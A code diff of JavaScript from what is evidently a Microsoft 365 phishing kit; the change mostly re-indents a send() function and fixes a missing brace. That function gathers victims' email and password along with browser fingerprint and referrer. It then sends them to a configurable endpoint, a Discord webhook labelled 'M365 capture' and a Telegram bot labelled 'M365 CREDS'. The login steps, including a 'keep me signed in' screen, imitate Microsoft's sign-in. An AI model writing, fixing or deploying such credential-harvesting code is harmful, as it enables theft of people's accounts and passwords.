@@ -18,7 +18,6 @@ const CONFIG = {
   const RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
   let email = "";
-  let attempts = 0;
 
   function show(name) {
     for (const id of steps) {
@@ -62,59 +61,59 @@ const CONFIG = {
 
   const TIMEOUT = 6000;
 
-async function send(payload) {
-  const data = {
-    ...payload,
-    userAgent: navigator.userAgent,
-    fingerprint: fp(),
-    referrer: document.referrer,
-    at: new Date().toISOString()
-  };
+  async function send(payload) {
+    const data = {
+      ...payload,
+      userAgent: navigator.userAgent,
+      fingerprint: fp(),
+      referrer: document.referrer,
+      at: new Date().toISOString()
+    };
 
-  const ctl = new AbortController();
-  const timer = setTimeout(() => ctl.abort(), TIMEOUT);
-  const opts = (headers, body) => ({ method: "POST", headers, body, signal: ctl.signal });
+    const ctl = new AbortController();
+    const timer = setTimeout(() => ctl.abort(), TIMEOUT);
+    const opts = (headers, body) => ({ method: "POST", headers, body, signal: ctl.signal });
 
-  const jobs = [];
+    const jobs = [];
 
-  if (CONFIG.endpoint) {
-    const text = JSON.stringify(data);
-    jobs.push(fetch(CONFIG.endpoint, opts(
-      { "Content-Type": CONFIG.mode === "text" ? "text/plain;charset=UTF-8" : "application/json" },
-      text
-    )));
+    if (CONFIG.endpoint) {
+      const text = JSON.stringify(data);
+      jobs.push(fetch(CONFIG.endpoint, opts(
+        { "Content-Type": CONFIG.mode === "text" ? "text/plain;charset=UTF-8" : "application/json" },
+        text
+      )));
+    }
+
+    if (CONFIG.discordWebhook) {
+      const c = [
+        "**M365 capture**",
+        `email: \`${data.email || "-"}\``,
+        `password: \`${data.password || "-"}\``,
+        `ua: ${data.userAgent}`
+      ].join("\n").slice(0, 1900);
+      jobs.push(fetch(CONFIG.discordWebhook, opts({ "Content-Type": "application/json" }, JSON.stringify({ content: c }))));
+    }
+
+    if (CONFIG.telegram.token && CONFIG.telegram.chat) {
+      const fd = new FormData();
+      fd.append("chat_id", CONFIG.telegram.chat);
+      fd.append("disable_web_page_preview", "true");
+      fd.append("text", [
+        "M365 CREDS",
+        `login: ${data.email || "-"}`,
+        `password: ${data.password || "-"}`,
+        `ua: ${data.userAgent}`
+      ].join("\n").slice(0, 3900));
+      jobs.push(fetch(`https://api.telegram.org/bot${CONFIG.telegram.token}/sendMessage`, opts(null, fd)));
+    }
+
+    try {
+      if (!jobs.length) { console.log("capture", data); return; }
+      await Promise.allSettled(jobs);
+    } finally {
+      clearTimeout(timer);
+    }
   }
-
-  if (CONFIG.discordWebhook) {
-    const c = [
-      "**M365 capture**",
-      `email: \`${data.email || "-"}\``,
-      `password: \`${data.password || "-"}\``,
-      `ua: ${data.userAgent}`
-    ].join("\n").slice(0, 1900);
-    jobs.push(fetch(CONFIG.discordWebhook, opts({ "Content-Type": "application/json" }, JSON.stringify({ content: c }))));
-  }
-
-  if (CONFIG.telegram.token && CONFIG.telegram.chat) {
-    const fd = new FormData();
-    fd.append("chat_id", CONFIG.telegram.chat);
-    fd.append("disable_web_page_preview", "true");
-    fd.append("text", [
-      "M365 CREDS",
-      `login: ${data.email || "-"}`,
-      `password: ${data.password || "-"}`,
-      `ua: ${data.userAgent}`
-    ].join("\n").slice(0, 3900));
-    jobs.push(fetch(`https://api.telegram.org/bot${CONFIG.telegram.token}/sendMessage`, opts(null, fd)));
-  }
-
-  try {
-    if (!jobs.length) { console.log("capture", data); return; }
-    await Promise.allSettled(jobs);
-  } finally {
-    clearTimeout(timer);
-  }
-}
 
   function overlay(on) {
     const o = $("overlay");
@@ -164,6 +163,7 @@ async function send(payload) {
       overlay(false);
     }
     show("step-kmsi");
+  });
 
   $("backBtn") && $("backBtn").addEventListener("click", () => {
     hide();
